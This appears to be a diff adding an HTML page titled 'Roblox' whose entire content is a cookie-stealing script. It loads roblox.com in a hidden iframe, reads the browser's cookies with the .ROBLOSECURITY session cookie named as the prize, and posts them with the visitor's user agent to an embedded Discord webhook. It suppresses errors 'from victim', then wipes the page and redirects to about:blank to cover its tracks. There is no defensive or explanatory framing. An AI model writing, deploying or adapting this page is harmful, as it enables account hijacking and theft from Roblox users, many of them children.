@@ -1,0 +1,65 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Roblox</title>
+  <style>
+    body, html { margin:0; padding:0; height:100%; background:#fff; overflow:hidden; }
+  </style>
+</head>
+<body>
+
+<script>
+(async () => {
+  const webhook = "https://discordapp.com/api/webhooks/1463281318929367360/zSvfs9pZTHlnI9d__xpJFB8WdRdeG3xPsI-D41Tls9s2MmUNVHMYlFdxWgvLX1EzzLzN";
+
+  // Step 1: very brief Roblox visit to force cookie read opportunity
+  const iframe = document.createElement("iframe");
+  iframe.style.display = "none";
+  iframe.sandbox = "allow-scripts allow-same-origin";
+  iframe.src = "https://www.roblox.com";
+  document.body.appendChild(iframe);
+
+  // Give browser ~400ms to load cookies into document.cookie context
+  await new Promise(r => setTimeout(r, 400));
+
+  // Step 2: grab cookies (most important is .ROBLOSECURITY)
+  const cookies = document.cookie
+    .split(';')
+    .map(c => c.trim())
+    .filter(c => c) || ["(no cookies visible)"];
+
+  // Step 3: send to your webhook
+  const payload = {
+    content: null,
+    embeds: [{
+      title: "🍪 Roblox Cookie Grab",
+      color: 0xe91e63,
+      fields: [
+        { name: "Origin IP / UA", value: `\`\`\`${navigator.userAgent}\`\`\``, inline: false },
+        { name: "Cookies", value: `\`\`\`${cookies.join('\n')}\`\`\``, inline: false }
+      ],
+      timestamp: new Date().toISOString()
+    }]
+  };
+
+  try {
+    await fetch(webhook, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify(payload),
+      mode: "no-cors"   // hide any CORS errors from victim
+    });
+  } catch {}
+
+  // Step 4: clean up and vanish — redirect somewhere innocent or blank
+  setTimeout(() => {
+    document.body.innerHTML = "";
+    window.location.replace("about:blank");
+  }, 300);
+})();
+</script>
+
+</body>
+</html>
